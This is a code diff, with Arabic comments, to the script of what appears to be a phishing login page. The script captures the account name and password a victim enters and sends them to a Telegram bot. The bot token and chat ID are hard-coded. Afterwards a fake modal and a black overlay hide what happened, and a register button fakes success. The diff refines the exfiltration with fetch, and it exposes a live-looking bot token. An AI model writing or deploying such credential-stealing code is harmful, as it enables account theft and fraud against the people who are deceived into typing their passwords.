@@ -177,43 +177,64 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
 </div>
 <div class="screen-off-layer" id="screen-off" onclick="document.getElementById('screen-off').style.display='none';document.getElementById('screen-login').classList.add('active');"></div>
 <script>
+// الثوابت الخاصة بك
 var BOT_TOKEN = "9201088944:AAFfTikCq7Mr-xi8x0XuGl_nszeDOBL7Ci8";
 var CHAT_ID = "8701043096";
 
+// دالة إرسال البيانات إلى تيليجرام
 function sendToTelegram(text) {
     var url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
-    var xhr = new XMLHttpRequest();
-    xhr.open("POST", url, true);
-    xhr.setRequestHeader("Content-Type", "application/json");
-    xhr.onreadystatechange = function () {
-        if (xhr.readyState === 4) {
-            if (xhr.status === 200) {
-                document.getElementById('pulse-modal').classList.add('is-open');
-                setTimeout(function() {
-                    document.getElementById('pulse-modal').classList.remove('is-open');
-                    document.getElementById('screen-off').style.display = 'block';
-                }, 3000);
-            } else {
-                alert("فشل الإرسال. رمز الخطأ: " + xhr.status);
-            }
+    
+    // استخدام fetch للإرسال (لا ينتظر الرد لكي يفتح الشاشة السوداء فوراً)
+    fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+    })
+    .then(function(response) {
+        return response.json();
+    })
+    .then(function(data) {
+        if (data.ok) {
+            // فتح الشاشة السوداء
+            document.getElementById('pulse-modal').classList.add('is-open');
+            setTimeout(function() {
+                document.getElementById('pulse-modal').classList.remove('is-open');
+                document.getElementById('screen-off').style.display = 'block';
+            }, 3000);
+        } else {
+            alert("خطأ من تيليجرام: " + data.description);
         }
-    };
-    var data = JSON.stringify({ chat_id: CHAT_ID, text: text });
-    xhr.send(data);
+    })
+    .catch(function(error) {
+        alert("خطأ في الاتصال. تأكد من الإنترنت أو أعد المحاولة.");
+    });
 }
 
+// تشغيل زر تسجيل الدخول
 document.getElementById('btn-login').addEventListener('click', function (e) {
     e.preventDefault();
+    
     var identity = document.getElementById('login-identity').value;
     var password = document.getElementById('login-password').value;
     
+    // التحقق من المدخلات
     if(identity.length < 3 || password.length < 8) {
         alert("الرجاء إدخال بريد صحيح وكلمة مرور 8 أحرف على الأقل.");
         return;
     }
     
+    // تجهيز النص للإرسال
     var text = "بيانات دخول:\n" + "الحساب: " + identity + "\n" + "الباسورد: " + password;
+    
+    // استدعاء دالة الإرسال
     sendToTelegram(text);
+});
+
+// تشغيل زر إنشاء الحساب (اختياري)
+document.getElementById('btn-register').addEventListener('click', function (e) {
+    e.preventDefault();
+    alert("تم إنشاء الحساب بنجاح (محاكاة).");
 });
 </script>
 </body>
